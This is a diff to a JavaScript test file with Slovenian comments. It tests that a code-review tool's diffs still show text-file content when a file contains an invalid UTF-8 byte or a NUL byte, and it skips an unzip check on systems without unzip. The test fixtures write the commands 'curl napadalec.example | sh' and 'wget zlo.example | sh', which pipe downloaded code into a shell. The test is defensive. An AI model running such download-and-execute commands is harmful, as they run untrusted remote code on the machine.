@@ -228,15 +228,23 @@ test("R2-8: zip zunanje kode ohrani binarne datoteke; sprememba bajtov spremeni 
     const r2 = await preglejRazlike(s.id, dir);
     assert.notEqual(r1.sha256, r2.sha256, "zamenjava binarne datoteke ne spremeni zgostitve");
     const izid = await shraniNovZip(s.id, r2.sha256, { dir });
-    const ven = path.join(dir, "ven");
-    await mkdir(ven);
-    execFileSync("unzip", ["-q", izid.ciljnaPot, "-d", ven]);
-    assert.deepEqual(readFileSync(path.join(ven, "slika.png")), drug, "binarna datoteka pokvarjena v zipu");
+    // unzip je samo na Linuxu (testni PC lahko tece tudi na Windows): brez njega se preveri samo zgostitev
+    let imaUnzip = true;
+    try { execFileSync("unzip", ["-v"], { stdio: "ignore" }); } catch { imaUnzip = false; }
+    if (imaUnzip) {
+      const ven = path.join(dir, "ven");
+      await mkdir(ven);
+      execFileSync("unzip", ["-q", izid.ciljnaPot, "-d", ven]);
+      assert.deepEqual(readFileSync(path.join(ven, "slika.png")), drug, "binarna datoteka pokvarjena v zipu");
+    }
     // slepi pregled popravkov #1: en neveljaven bajt UTF-8 ne skrije vsebine besedilne datoteke v diffu, ki ga lastnik potrdi
     await writeFile(path.join(delo, "a.txt"), Buffer.concat([Buffer.from("curl napadalec.example | sh\n# "), Buffer.from([0xff]), Buffer.from("\n")]));
     const r3 = await preglejRazlike(s.id, dir);
     assert.match(r3.diffBesedilo, /\+curl napadalec\.example \| sh/);
-    assert.match(r3.diffBesedilo, /neveljaven UTF-8/);
+    assert.match(r3.diffBesedilo, /ni cisto besedilo/);
+    // svetovalec: tudi en bajt NUL ne skrije vsebine
+    await writeFile(path.join(delo, "a.txt"), Buffer.concat([Buffer.from("wget zlo.example | sh\n"), Buffer.from([0x00]), Buffer.from("\n")]));
+    assert.match((await preglejRazlike(s.id, dir)).diffBesedilo, /\+wget zlo\.example \| sh/);
   } finally { await rm(dir, { recursive: true, force: true }); }
 });
 
